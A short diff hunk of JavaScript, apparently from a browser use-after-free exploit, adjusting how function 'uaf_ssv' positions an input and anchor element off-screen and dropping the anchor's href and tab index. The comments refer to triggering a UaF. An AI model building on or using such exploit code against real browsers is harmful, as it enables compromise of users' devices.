@@ -190,15 +190,13 @@ function prepare_uaf() {
 // do. that field is a RefPtr, thus preventing a UaF if we cache "state1"
 async function uaf_ssv(fsets, index, save_pop = false) {
     const views = [];
-    const input = document.createElement('input');
+const input = document.createElement('input');
     input.style.position = 'absolute';
-    input.style.top = '0px';
+    input.style.top = '-100px';
     const foo = document.createElement('a');
     foo.id = 'foo';
-    foo.href = '#foo';
-    foo.tabIndex = 0;
     foo.style.position = 'absolute';
-    foo.style.top = '1500px';
+    foo.style.top = '-100px';
 
     // debug_log(`ssv_len: ${hex(ssv_len)}`);
 
